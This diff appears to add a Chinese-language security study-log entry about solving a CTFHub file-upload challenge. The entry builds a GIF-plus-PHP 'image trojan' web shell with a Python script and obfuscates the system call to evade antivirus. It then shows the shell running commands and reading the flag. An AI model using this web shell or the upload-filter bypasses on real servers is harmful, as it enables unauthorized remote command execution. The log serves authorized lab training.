@@ -1417,3 +1417,119 @@ L4 设计攻击链    ❌ 远
 所有测试都在 CTFHub 授权靶场。SQL 注入能拖库，未经授权对真实网站使用是违法的。
 
 **下阶段目标**：回到文件上传的「文件头检查」，或者开始 XSS；补 PHP 基础；准备上 TryHackMe。
+# 2026年12月6日 学习日志 (Day 37)
+
+**核心任务**：CTFHub「文件上传 · 文件头检测」通关，第一次做"图片马"；搞懂了 `getimagesize` 和"假文件头"的区别。
+
+### 📌 今日硬核知识点
+
+**1. `getimagesize()` 要的是"真图片"**
+
+```php
+if (!getimagesize($file)) {
+    die("文件类型不正确");
+}
+```
+
+**它不是看开头几个字节，是完整解析图片结构**（宽高、数据块、结束符）。
+
+**2. 假 `GIF89a` 骗不过**
+
+```
+GIF89a<?php ... ?>
+```
+
+只有 6 字节文件头，后面直接跟代码 → 缺数据块 → `getimagesize` 解析失败 → 拒绝。
+
+**3. 正确做法：图片马**
+
+```
+[完整 GIF 图片][php 代码]
+```
+
+- 图片部分完整 → `getimagesize` 通过 ✅
+- php 代码在图片之外 → 按 `.php` 后缀执行 ✅
+
+**4. 后缀决定"怎么处理"**
+
+| 文件名 | 处理方式 | 能执行 |
+|---|---|---|
+| `shell.php` | 当 PHP 执行 | ✅ |
+| `shell.gif` | 当图片返回 | ❌ |
+
+**后缀是"走哪个处理流程"，内容只是"过不过检查"。**
+
+**5. 这关不查后缀**
+
+服务器只查内容（`getimagesize`），后缀不管。所以 `.php` 直接过，不用绕。
+
+### 🚀 实战项目演练
+
+**制作图片马**
+
+```python
+from PIL import Image
+import io
+
+img = Image.new("RGB", (1, 1), (255, 255, 255))
+buf = io.BytesIO()
+img.save(buf, format="GIF")
+gif_bytes = buf.getvalue()
+
+php = b"<?php $f='sys'.'tem'; $f($_GET['c']); ?>"
+payload = gif_bytes + php
+
+with open("shell.php", "wb") as f:
+    f.write(payload)
+```
+
+**上传 + 执行**
+
+```
+① 上传 shell_gif_real.php → 成功（上传文件相对路径 upload/shell_gif_real.php）
+② 访问 ?c=id → uid=33(www-data)... ✅
+③ ?c=find / -name "flag*" → /var/www/html/flag_165934028.php
+④ ?c=cat /var/www/html/flag_165934028.php → ctfhub{8bbec607ed07116a42168c66}
+```
+
+**flag：`ctfhub{8bbec607ed07116a42168c66}`**
+
+### 🐛 踩坑与 Debug 记录
+
+1. **假 GIF89a 失败**：`GIF89a<?php...?>` 报"文件类型不正确"——`getimagesize` 要完整图片
+2. **Windows Defender 拦截**：`<?php system(...) ?>` 被当病毒，读写失败
+   - 解决：拆字符串 `$f='sys'.'tem'`
+3. **`.gif` 后缀不执行**：能传上去、能过检查，但服务器只当图片返回
+4. **URL 空格丢失**：`?c=cat /path` 空格丢了，命令变成 `cat/path`
+   - 解决：用 Python `params` 自动编码
+5. **PowerShell 5.1 不支持 `-AsByteStream`**：读字节用 `[System.IO.File]::ReadAllBytes`
+6. **上传少 submit 参数**：只传文件不传 `submit`，服务器不处理（返回空表单）
+
+### 💡 认知突破与安全底线
+
+**1. "文件头"不是"开头几个字节"**
+
+之前以为加 `GIF89a` 就行，实际 `getimagesize` 要**完整可解析的图片**。
+
+**安全检测的"深度"决定了绕过难度：**
+```
+查后缀   → 改包就行
+查 MIME  → 改 Content-Type
+查文件头 → 要真图片
+查完整图 → 要二次渲染绕过
+```
+
+**2. 图片马的思路**
+
+```
+图片 = 合法的"外壳"
+php  = 藏在里面的"货物"
+```
+
+和"藏东西"的思路一样：**外壳越真，检查越容易过。**
+
+**3. 白帽子红线**
+
+所有测试都在 CTFHub 授权靶场。图片马是常用的 webshell 上传手法，未经授权对真实网站使用是违法的。
+
+**下阶段目标**：文件上传剩下的关卡（`.htaccess`、00 截断、双写后缀）；或者开始 XSS。
